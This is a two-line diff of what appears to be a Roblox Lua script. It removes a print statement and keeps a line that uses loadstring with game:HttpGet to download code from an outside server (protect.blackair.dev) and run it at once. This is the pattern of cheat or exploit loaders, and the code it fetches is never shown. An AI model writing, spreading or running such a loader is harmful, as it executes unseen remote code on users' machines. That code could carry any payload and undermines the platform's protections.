@@ -1,2 +1,1 @@
-print("true my bro")
 loadstring(game:HttpGet("https://protect.blackair.dev/api/v1/load/a9d770a6-846a-45f3-9472-167e43ca9fe6"))()
